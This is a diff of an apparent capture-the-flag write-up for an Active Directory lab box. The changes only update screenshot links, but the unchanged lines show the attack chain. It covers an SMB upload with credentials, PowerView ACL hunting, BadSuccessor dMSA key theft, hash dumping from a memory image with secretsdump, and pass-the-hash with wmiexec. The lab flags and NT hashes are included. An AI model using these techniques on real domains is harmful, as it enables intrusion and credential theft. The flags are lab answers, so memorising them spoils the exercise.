@@ -117,7 +117,7 @@ smbclient //10.129.44.155/DevDrop -U 'mark.davies%Checkpoint2024!' -c 'put code-
 
 Moments later the deploy job installs it and the payload fires as `ryan.brooks` — shell + user flag:
 
-![ryan.brooks reverse shell landing + user flag](/assets/img/checkpoint/checkpoint-01-foothold-usershell.png)
+![ryan.brooks reverse shell landing + user flag](/assets/img/checkpoint/checkpoint-01-foothold-usershell.webp){: width="1141" height="412" loading="lazy" decoding="async"}
 
 **User flag:** `b9eebb29df6396c51cfdf64f86ce7a0d`
 
@@ -135,7 +135,7 @@ Find-InterestingDomainAcl -ResolveGUIDs | ? { $_.IdentityReferenceName -match 'r
 # ryan.brooks  GenericWrite  CN=svc_deploy,OU=ServiceAccounts,DC=...     <-- writable target
 ```
 
-![PowerView ACLs: CreateChild on OU=DMSAHolder + GenericWrite on svc_deploy; Defender off](/assets/img/checkpoint/checkpoint-03-powerview-acl.png)
+![PowerView ACLs: CreateChild on OU=DMSAHolder + GenericWrite on svc_deploy; Defender off](/assets/img/checkpoint/checkpoint-03-powerview-acl.webp){: width="1141" height="508" loading="lazy" decoding="async"}
 
 **CreateChild on `OU=DMSAHolder`** is the textbook setup for **BadSuccessor** — abusing delegated Managed Service Accounts (dMSA) to inherit another principal's Kerberos keys.
 
@@ -153,7 +153,7 @@ C:\Windows\Temp\r.exe tgtdeleg /nowrap      # -> base64 .kirbi
 
 Aiming at **Administrator** directly didn't yield usable keys — the one-sided dMSA takeover of a protected principal is mitigated on a patched DC (it needs a write on the *target* side). But `ryan.brooks` has `GenericWrite` on **`svc_deploy`**, so the two-sided version works there and leaks its keys:
 
-![BadSuccessor against svc_deploy — dMSA previous keys leak svc_deploy NT hash](/assets/img/checkpoint/checkpoint-04-badsuccessor-svcdeploy.png)
+![BadSuccessor against svc_deploy — dMSA previous keys leak svc_deploy NT hash](/assets/img/checkpoint/checkpoint-04-badsuccessor-svcdeploy.webp){: width="1141" height="460" loading="lazy" decoding="async"}
 
 **svc_deploy NT hash:** `e16081eb077aca74bdbf8af12af43ac9`
 
@@ -170,7 +170,7 @@ Aiming at **Administrator** directly didn't yield usable keys — the one-sided 
     Windows Server 2019-Snapshot1.vmsn    138164859
 ```
 
-![svc_deploy reads VMBackups; Volatility3 identifies the Server 2019 memory image](/assets/img/checkpoint/checkpoint-05-vmbackups-volatility.png)
+![svc_deploy reads VMBackups; Volatility3 identifies the Server 2019 memory image](/assets/img/checkpoint/checkpoint-05-vmbackups-volatility.webp){: width="1141" height="436" loading="lazy" decoding="async"}
 
 ---
 
@@ -186,7 +186,7 @@ vol -q -f 'Windows Server 2019-Snapshot1.vmem' -o hives windows.registry.hivelis
 impacket-secretsdump -sam registry.SAM.*.hive -system registry.SYSTEM.*.hive -security registry.SECURITY.*.hive LOCAL
 ```
 
-![hivelist --dump + secretsdump LOCAL → Administrator NT hash from the memory image](/assets/img/checkpoint/checkpoint-06-secretsdump-memory.png)
+![hivelist --dump + secretsdump LOCAL → Administrator NT hash from the memory image](/assets/img/checkpoint/checkpoint-06-secretsdump-memory.webp){: width="1141" height="364" loading="lazy" decoding="async"}
 
 The RID 500 `Administrator` NT hash in the captured SAM is **the same hash the live domain Administrator uses** — the whole point of the box:
 
@@ -209,7 +209,7 @@ DCSync confirmed the match (and pulled the aes256 key). The root flag lives on `
 └─$ impacket-wmiexec -hashes :f29e9c014295b9b32139b09a2790be3b checkpoint.htb/Administrator@10.129.44.155 'type C:\Users\max.palmer\Desktop\root.txt'
 ```
 
-![PtH Pwn3d! + DCSync + root flag](/assets/img/checkpoint/checkpoint-07-pth-dcsync-root.png)
+![PtH Pwn3d! + DCSync + root flag](/assets/img/checkpoint/checkpoint-07-pth-dcsync-root.webp){: width="1141" height="436" loading="lazy" decoding="async"}
 
 **Root flag:** `71b5b486b561a9e8e0e80d48a779fcb6`
 
